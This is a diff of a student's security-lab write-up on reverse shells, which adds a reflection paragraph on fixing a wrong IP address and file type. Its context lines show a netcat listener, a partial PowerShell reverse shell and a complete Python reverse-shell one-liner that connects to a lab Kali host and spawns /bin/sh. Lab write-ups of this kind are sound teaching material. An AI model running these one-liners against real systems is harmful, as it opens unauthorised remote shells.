@@ -33,3 +33,6 @@ powershell -c "$client = New-Object System.Net.Sockets.TCPClient('10.0.17.125',4
 - On my kali VM, is used the command ```nc -nlvp 4449``` to listen for connections on port 4449.
 - On sec335-rocky, I typed the command ```python3 -c 'import socket,os,pty;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.0.17.125",4449));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);pty.spawn("/bin/sh")'```
 - This gave me shell access to sec335-rocky from my Kali VM.
+
+## Reflection: 
+This lab taught me about various way of using reverse shells and the different vulnerabilities that systems may have. In this lab, I did struggle at first in getting a reverse shell on Pippin, but I later found out that I had the incorrect IP address in the zmorprs.sh file and I had the filetype as .php instead of .sh, but once I fixed the errors, I smoothly carried on throughout the lab.
